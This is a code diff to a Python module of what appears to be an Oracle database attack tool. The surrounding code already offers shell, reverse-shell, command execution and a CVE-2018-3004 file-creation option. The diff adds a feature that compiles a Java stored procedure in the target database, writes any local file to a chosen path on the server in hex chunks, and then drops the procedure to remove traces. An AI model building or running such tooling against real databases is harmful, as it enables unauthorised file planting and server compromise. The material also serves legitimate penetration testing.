@@ -122,6 +122,31 @@ CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSListDir" AS
 		self.SOURCE_DROP_LIST_DIR_CLASS = "DROP JAVA SOURCE \"OSListDir\""
 		self.SOURCE_DROP_LIST_DIR_RAW = "DROP FUNCTION oslsdir_raw"
 		self.SOURCE_DROP_LIST_DIR = "DROP FUNCTION oslsdir"
+		# Upload a local file with java.io (runs inside the JVM; no OS command). The file is sent in
+		# hex-encoded chunks (hex needs no library, so it works from Oracle 11.1's Java 1.5 to 21c).
+		# First chunk truncates/creates the remote file (append=false), the rest append.
+		self.SOURCE_UPLOAD_CLASS = r"""
+CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSUploadFile" AS
+  import java.io.*;
+  public class OSUploadFile {
+	public static String append(String path, String hexChunk, int truncateFirst) {
+	  try {
+		byte[] data = new byte[hexChunk.length()/2];
+		for (int i = 0; i < data.length; i++) {
+		  data[i] = (byte) Integer.parseInt(hexChunk.substring(2*i, 2*i+2), 16);
+		}
+		FileOutputStream fos = new FileOutputStream(path, truncateFirst == 0);
+		fos.write(data);
+		fos.close();
+		return "OK";
+	  } catch (Exception ex) {
+		return "Exception: " + ex.getMessage();
+	  }
+	}
+  }"""
+		self.SOURCE_UPLOAD_CREATE_FUNCTION = "CREATE OR REPLACE FUNCTION osupload (p_path IN VARCHAR2, p_hex IN VARCHAR2, p_trunc IN NUMBER) RETURN VARCHAR2 AS LANGUAGE JAVA NAME 'OSUploadFile.append (java.lang.String, java.lang.String, int) return java.lang.String';"
+		self.SOURCE_DROP_UPLOAD_CLASS = "DROP JAVA SOURCE \"OSUploadFile\""
+		self.SOURCE_DROP_UPLOAD_FUNCTION = "DROP FUNCTION osupload"
 		self.LINUX_CMD_ERROR = 'No such file or directory'
 		self.JAVA_SESSION_CLEARED = "Java session state cleared"
 		
@@ -244,6 +269,81 @@ CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSListDir" AS
 				self.args['print'].printOSCmdOutput(result)
 		self.deleteClassAndFunctionToListDir()
 		return result
+
+	def createClassAndFunctionToUpload(self):
+		'''
+		CREATE AND COMPILE the OSUploadFile JAVA CLASS and the function to call it
+		'''
+		logging.info("Create and compile the java class to upload files")
+		status = self.__execPLSQL__(self.SOURCE_UPLOAD_CLASS)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create and compile the java class: {0}".format(self.cleanError(status)))
+			return status
+		status = self.__execPLSQL__(self.SOURCE_UPLOAD_CREATE_FUNCTION)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create function to call java: {0}".format(self.cleanError(status)))
+			return status
+		return True
+
+	def deleteClassAndFunctionToUpload(self):
+		'''
+		Delete the OSUploadFile JAVA CLASS and the created function
+		'''
+		logging.info("Delete the PL/SQL function and java class created for upload")
+		status = self.__execPLSQL__(self.SOURCE_DROP_UPLOAD_FUNCTION)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the function: {0}".format(self.cleanError(status)))
+		status = self.__execPLSQL__(self.SOURCE_DROP_UPLOAD_CLASS)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the class: {0}".format(self.cleanError(status)))
+			return status
+		return True
+
+	def uploadFile(self, localPath, remotePath):
+		'''
+		Upload a local file to remotePath on the server using java.io (no OS command).
+		The file is sent in hex-encoded chunks via bound parameters (callfunc), so there is no
+		SQL string-literal length limit. Returns True on success, else False/Exception.
+		'''
+		try:
+			localFile = open(localPath, 'rb')
+			content = localFile.read()
+			localFile.close()
+		except Exception as e:
+			self.args['print'].badNews("Impossible to read the local file `{0}`: {1}".format(localPath, str(e)))
+			return False
+		status = self.createClassAndFunctionToUpload()
+		if status != True:
+			self.args['print'].badNews("Impossible to use the JAVA library to upload a file: {0}".format(str(status)))
+			return status
+		CHUNK = 16000  # bytes per call => 32000 hex chars, under the 32767 VARCHAR2 limit
+		total = len(content)
+		ok = True
+		cursor = self.args['dbcon'].cursor()
+		try:
+			offset = 0
+			first = True
+			# A loop that also handles the empty-file case (one call with an empty chunk)
+			while offset < total or first:
+				chunk = content[offset:offset+CHUNK]
+				hexChunk = chunk.hex()
+				truncate = 1 if first else 0
+				res = cursor.callfunc('osupload', str, [remotePath, hexChunk, truncate])
+				if res is None or (isinstance(res, str) and res.startswith('Exception')):
+					ok = False
+					self.args['print'].badNews("Upload failed at offset {0}: {1}".format(offset, res))
+					break
+				offset += CHUNK
+				first = False
+		except Exception as e:
+			ok = False
+			self.args['print'].badNews("Impossible to upload the file `{0}`: {1}".format(localPath, self.cleanError(e)))
+		finally:
+			cursor.close()
+		self.deleteClassAndFunctionToUpload()
+		if ok == True:
+			self.args['print'].goodNews("Uploaded `{0}` ({1} bytes) to `{2}` on the {3} server".format(localPath, total, remotePath, self.args['server']))
+		return ok
 
 	def __runOSCmd__ (self, cmd, printResponse=True, retryNb=1):
 		'''
@@ -451,7 +551,7 @@ def runjavaModule(args):
 	Run the JAVA module
 	'''
 	status = True
-	if checkOptionsGivenByTheUser(args,["test-module", "shell", "reverse-shell", "exec", "ls", "create-file-CVE-2018-3004"]) == False : return EXIT_MISS_ARGUMENT
+	if checkOptionsGivenByTheUser(args,["test-module", "shell", "reverse-shell", "exec", "ls", "upload", "create-file-CVE-2018-3004"]) == False : return EXIT_MISS_ARGUMENT
 	java = Java(args)
 	status = java.connection(stopIfError=True)
 	if args['test-module'] == True :
@@ -468,6 +568,10 @@ def runjavaModule(args):
 	if args['ls'] != None:
 		args['print'].title("List the directory `{0}` on the {1} server (java.io.File)".format(args['ls'],args['server']))
 		status = java.listDirectory(path=args['ls'], printResponse=True)
+	#Option 1c: upload a local file with java.io (no OS command executed)
+	if args['upload'] != None:
+		args['print'].title("Upload `{0}` to `{1}` on the {2} server (java.io)".format(args['upload'][0],args['upload'][1],args['server']))
+		status = java.uploadFile(localPath=args['upload'][0], remotePath=args['upload'][1])
 	#Option 2: shell
 	if args['shell'] == True:
 		args['print'].title("Try to give you a pseudo shell to the {0} server".format(args['server']))
